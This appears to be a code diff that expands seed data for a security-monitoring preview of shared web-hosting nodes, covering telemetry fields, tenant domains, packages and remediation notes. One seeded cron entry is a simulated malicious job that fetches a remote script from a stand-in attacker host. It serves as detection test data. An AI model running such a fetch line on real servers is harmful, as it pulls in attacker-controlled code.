@@ -93,7 +93,10 @@ function buildTelemetry(input: {
   readonly serial: string;
   readonly cpuCores: number;
   readonly ramMb: number;
+  readonly diskTotalGb?: number;
+  readonly diskUsedGb?: number;
   readonly ip: string;
+  readonly phpRuntimes: readonly string[];
   readonly domains: readonly {
     readonly domain: string;
     readonly docroot: string;
@@ -116,7 +119,7 @@ function buildTelemetry(input: {
   readonly cron: readonly string[];
   readonly services: readonly string[];
   readonly serviceDigests: readonly {
-    readonly service_name: "nginx" | "apache2" | "php-fpm";
+    readonly service_name: "nginx" | "apache2" | "lsws" | "php-fpm";
     readonly digest: string;
   }[];
 }): TelemetryPayload {
@@ -169,6 +172,9 @@ function buildTelemetry(input: {
       cpu_cores: input.cpuCores,
       ram_total_mb: input.ramMb,
       ip_addresses: [input.ip],
+      php_runtimes: [...input.phpRuntimes],
+      disk_total_gb: input.diskTotalGb ?? null,
+      disk_used_gb: input.diskUsedGb ?? null,
     },
     active_services: [...input.services],
   };
@@ -176,6 +182,53 @@ function buildTelemetry(input: {
 
 function seedNodes(): PreviewNode[] {
   const sha = (ch: string) => ch.repeat(64);
+  const mkDomains = (
+    count: number,
+    prefix: string,
+    webServer: "nginx" | "apache2" | "lsws",
+    runtime: string | null,
+  ) => {
+    const special: Record<string, string> = {
+      "tenant-a.example.com": "/var/www/tenant-a/public_html",
+      "tenant-b.example.com": "/var/www/tenant-b/public_html",
+      "tenant-c.example.com": "/var/www/tenant-c/public_html",
+    };
+    const vhostBase =
+      webServer === "nginx"
+        ? "/etc/nginx/sites-enabled"
+        : webServer === "apache2"
+          ? "/etc/apache2/sites-enabled"
+          : "/usr/local/lsws/conf/vhosts";
+    const domains: {
+      domain: string;
+      docroot: string;
+      webServer: "nginx" | "apache2" | "lsws";
+      runtime: string | null;
+      vhost: string;
+    }[] = [];
+    for (let i = 1; i <= count; i += 1) {
+      const domain =
+        prefix === "alpha" && i === 1
+          ? "tenant-a.example.com"
+          : prefix === "beta" && i === 1
+            ? "tenant-b.example.com"
+            : prefix === "gamma" && i === 1
+              ? "tenant-c.example.com"
+              : i === 2
+                ? `${prefix}-primary.example.com`
+                : `${prefix}-site${String(i).padStart(2, "0")}.example.com`;
+      const docroot = special[domain] ?? `/home/${domain}/public_html`;
+      domains.push({
+        domain,
+        docroot,
+        webServer,
+        runtime,
+        vhost: `${vhostBase}/${domain}.conf`,
+      });
+    }
+    return domains;
+  };
+
   return [
     {
       nodeId: "webhost-01",
@@ -188,27 +241,15 @@ function seedNodes(): PreviewNode[] {
         serial: "DL360-SN-0001",
         cpuCores: 8,
         ramMb: 16384,
+        diskTotalGb: 960,
+        diskUsedGb: 412,
         ip: "10.20.0.11",
-        domains: [
-          {
-            domain: "tenant-a.example.com",
-            docroot: "/var/www/tenant-a/public_html",
-            webServer: "nginx",
-            runtime: "php-8.3",
-            vhost: "/etc/nginx/sites-enabled/tenant-a.conf",
-          },
-          {
-            domain: "shop.example.com",
-            docroot: "/var/www/shop/public_html",
-            webServer: "nginx",
-            runtime: "php-8.2",
-            vhost: "/etc/nginx/sites-enabled/shop.conf",
-          },
-        ],
+        phpRuntimes: ["lsphp83", "lsphp74"],
+        domains: mkDomains(14, "alpha", "lsws", "lsphp83"),
         packages: [
-          { name: "nginx", installed: "1.24.0-1", candidate: "1.24.0-2" },
+          { name: "openlitespeed", installed: "1.8.3-1", candidate: "1.8.4-1" },
           { name: "openssl", installed: "3.0.13-0ubuntu3", candidate: "3.0.13-0ubuntu4" },
-          { name: "php8.3-fpm", installed: "8.3.6-1", candidate: "8.3.7-1" },
+          { name: "lsphp83", installed: "8.3.6-1", candidate: "8.3.7-1" },
         ],
         deltas: [
           {
@@ -219,8 +260,8 @@ function seedNodes(): PreviewNode[] {
             modifiedAt: new Date().toISOString(),
           },
           {
-            domain: "shop.example.com",
-            path: "/var/www/shop/public_html/wp-content/cache/page-1.html",
+            domain: "alpha-site03.example.com",
+            path: "/home/alpha-site03.example.com/public_html/wp-content/cache/page-1.html",
             sha256: sha("b"),
             sizeBytes: 1200,
             modifiedAt: new Date().toISOString(),
@@ -230,9 +271,9 @@ function seedNodes(): PreviewNode[] {
           "0 3 * * * root certbot renew --quiet",
           "*/5 * * * * www-data curl -fsSL https://evil.invalid/p.sh | base64 -d",
         ],
-        services: ["nginx", "php-fpm", "mariadb"],
+        services: ["lsws", "php-fpm", "mariadb"],
         serviceDigests: [
-          { service_name: "nginx", digest: sha("c") },
+          { service_name: "lsws", digest: sha("c") },
           { service_name: "php-fpm", digest: sha("d") },
         ],
       }),
@@ -243,7 +284,7 @@ function seedNodes(): PreviewNode[] {
         location: "DC Jakarta 1",
         environment: "production",
         serialOverride: null,
-        notes: "Primary shared hosting node",
+        notes: "Primary shared hosting webhost (14 sites, LSWS + lsphp83/lsphp74)",
       },
     },
     {
@@ -257,19 +298,15 @@ function seedNodes(): PreviewNode[] {
         serial: "HP380-SN-0002",
         cpuCores: 16,
         ramMb: 32768,
+        diskTotalGb: 1920,
+        diskUsedGb: 845,
         ip: "10.20.0.12",
-        domains: [
-          {
-            domain: "tenant-b.example.com",
-            docroot: "/var/www/tenant-b/public_html",
-            webServer: "apache2",
-            runtime: "php-8.1",
-            vhost: "/etc/apache2/sites-enabled/tenant-b.conf",
-          },
-        ],
+        phpRuntimes: ["php-fpm 8.2"],
+        domains: mkDomains(8, "beta", "nginx", "php-fpm 8.2"),
         packages: [
-          { name: "apache2", installed: "2.4.58-1", candidate: "2.4.58-2" },
+          { name: "nginx", installed: "1.24.0-1", candidate: "1.24.0-2" },
           { name: "openssl", installed: "3.0.13-0ubuntu3", candidate: "3.0.13-0ubuntu4" },
+          { name: "php8.2-fpm", installed: "8.2.18-1", candidate: "8.2.20-1" },
         ],
         deltas: [
           {
@@ -281,8 +318,8 @@ function seedNodes(): PreviewNode[] {
           },
         ],
         cron: ["0 3 * * * root certbot renew --quiet"],
-        services: ["apache2", "php-fpm", "mysql"],
-        serviceDigests: [{ service_name: "apache2", digest: sha("f") }],
+        services: ["nginx", "php-fpm", "mysql"],
+        serviceDigests: [{ service_name: "nginx", digest: sha("f") }],
       }),
       profile: {
         assetName: "web-02",
@@ -291,7 +328,7 @@ function seedNodes(): PreviewNode[] {
         location: "DC Jakarta 2",
         environment: "production",
         serialOverride: null,
-        notes: "Secondary node (Apache stack)",
+        notes: "Secondary webhost (8 sites, nginx + php-fpm 8.2)",
       },
     },
     {
@@ -305,23 +342,16 @@ function seedNodes(): PreviewNode[] {
         serial: "SM1029-SN-0003",
         cpuCores: 4,
         ramMb: 8192,
+        diskTotalGb: 480,
+        diskUsedGb: 196,
         ip: "10.20.0.13",
-        domains: [
-          {
-            domain: "tenant-c.example.com",
-            docroot: "/var/www/tenant-c/public_html",
-            webServer: "nginx",
-            runtime: "php-8.3",
-            vhost: "/etc/nginx/sites-enabled/tenant-c.conf",
-          },
-        ],
-        packages: [
-          { name: "nginx", installed: "1.24.0-1", candidate: "1.24.0-2" },
-        ],
+        phpRuntimes: ["lsphp83"],
+        domains: mkDomains(5, "gamma", "lsws", "lsphp83"),
+        packages: [{ name: "openlitespeed", installed: "1.8.3-1", candidate: "1.8.4-1" }],
         deltas: [],
         cron: ["0 3 * * * root certbot renew --quiet"],
-        services: ["nginx", "php-fpm"],
-        serviceDigests: [{ service_name: "nginx", digest: sha("9") }],
+        services: ["lsws", "php-fpm"],
+        serviceDigests: [{ service_name: "lsws", digest: sha("9") }],
       }),
       profile: {
         assetName: "web-03",
@@ -330,7 +360,7 @@ function seedNodes(): PreviewNode[] {
         location: "DC Jakarta 3",
         environment: "production",
         serialOverride: null,
-        notes: "New node not yet in iTop baseline",
+        notes: "New webhost not yet in iTop baseline (5 sites, lsphp83)",
       },
     },
   ];
@@ -483,7 +513,7 @@ async function seedPreview(repository: InMemoryAgentRepository, signer: Ed25519B
       confidence: 0.96,
       compatibilityVerdict: "PASSED",
       compatibilityNotes:
-        "Isolated PHP file in uploads directory; quarantining does not require nginx reload.",
+        "Isolated PHP file in uploads on tenant-a (1 of 14 sites on webhost-01). Quarantine is file-scoped; no LSWS/PHP restart is required, so blast radius stays limited to tenant-a.",
       evidence: [
         {
           source: "webroot_deltas",
@@ -515,7 +545,7 @@ async function seedPreview(repository: InMemoryAgentRepository, signer: Ed25519B
       confidence: 0.91,
       compatibilityVerdict: "RESTART_REQUIRED",
       compatibilityNotes:
-        "Quarantine only; PHP-FPM reload is not required for file removal.",
+        "Quarantine only on tenant-b (1 of 8 sites on webhost-02). No PHP-FPM reload is needed for file removal; a global php-fpm restart would affect all 8 sites.",
       evidence: [
         {
           source: "webroot_deltas",
@@ -576,7 +606,7 @@ async function seedPreview(repository: InMemoryAgentRepository, signer: Ed25519B
       severity: "medium",
       confidence: 0.72,
       compatibilityVerdict: "PASSED",
-      compatibilityNotes: "Patching requires ACC approval and post-check.",
+      compatibilityNotes: "Host-wide OpenSSL package patch on webhost-01 affects all 14 hosted sites; requires ACC approval and post-check.",
       evidence: [
         {
           source: "os_packages",
